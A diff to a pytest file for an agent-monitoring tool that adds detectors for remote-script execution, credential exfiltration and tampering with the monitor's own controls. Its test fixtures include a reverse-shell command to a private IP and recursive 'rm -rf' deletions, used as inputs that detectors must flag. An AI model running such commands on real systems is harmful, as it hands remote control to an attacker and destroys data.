@@ -46,6 +46,11 @@ class TestClassification:
             "sensitive_directory", "credential_access", "suspicious_host",
             "suspicious_port", "data_upload", "undeclared_egress", "skill_network",
             "new_skill", "skill_chain", "skill_install",
+            # Download-and-run outside skills: risk class (board, gap 2 of
+            # the 2026-12-17 sweep).
+            "remote_script",
+            # The agent changing agentwatch's own controls (round-2 red team).
+            "monitor_tamper",
         })
 
     @pytest.mark.parametrize(("cls", "classes"), [
@@ -56,6 +61,8 @@ class TestClassification:
         (privilege.MassFileOperationDetector, {"mass_delete": "risk", "mass_overwrite": "risk"}),
         (privilege.SensitiveDirectoryAccessDetector, {"sensitive_directory": "risk"}),
         (credentials.CredentialAccessDetector, {"credential_access": "risk"}),
+        (credentials.CommandCredentialAccessDetector, {"credential_access": "risk"}),
+        (credentials.CredentialExfiltrationDetector, {"credential_exfil": "compromise"}),
         (network.NetworkAnomalyDetector,
          {"suspicious_host": "risk", "suspicious_port": "risk", "data_upload": "risk"}),
         (network.UndeclaredEgressDetector, {"undeclared_egress": "risk"}),
@@ -63,6 +70,8 @@ class TestClassification:
         (supply_chain.NewSkillExecutionDetector, {"new_skill": "risk"}),
         (supply_chain.SkillChainDetector, {"skill_chain": "risk"}),
         (supply_chain.SkillInstallDetector, {"skill_install": "risk"}),
+        (supply_chain.RemoteScriptDetector, {"remote_script": "risk"}),
+        (privilege.MonitorTamperDetector, {"monitor_tamper": "risk"}),
     ])
     def test_every_signal_is_classified_on_purpose(self, cls, classes):
         """A detector that starts emitting a new signal must be classified
@@ -76,7 +85,8 @@ class TestClassification:
         """Every signal literal in privilege.py belongs to a test row above."""
         found = set(re.findall(r'signal="([a-z_]+)"', inspect.getsource(privilege)))
         assert found == {"privilege_escalation", "dangerous_command", "takeover_command",
-                         "mass_delete", "mass_overwrite", "sensitive_directory"}
+                         "mass_delete", "mass_overwrite", "sensitive_directory",
+                         "monitor_tamper"}
 
     @pytest.mark.parametrize("signal", [
         "prompt_injection", "hidden_instruction", "indirect_injection",
@@ -213,7 +223,7 @@ class TestTakeoverCommands:
         }
         assert "dangerous_command" not in {w["signal"] for w in data["warnings"]}
 
-    @pytest.mark.parametrize("commands", [["rm -rf /tmp/x"], ["sudo rm -rf /tmp"]])
+    @pytest.mark.parametrize("commands", [["rm -rf /opt/x"], ["sudo rm -rf /tmp"]])
     def test_destructive_alone_is_at_risk(self, tmp_path, commands):
         code, data = _scan(_bash_log(tmp_path / "s.jsonl", commands))
         assert code == 1, data
@@ -227,7 +237,7 @@ class TestTakeoverCommands:
         """Both are reported: the first destructive command in the window must
         not mask a takeover command after it."""
         code, data = _scan(_bash_log(tmp_path / "s.jsonl", [
-            "rm -rf /tmp/build", "ls", "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1",
+            "rm -rf /opt/build", "ls", "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1",
         ]))
         assert code == 2, data
         signals = {w["signal"] for w in data["warnings"]}
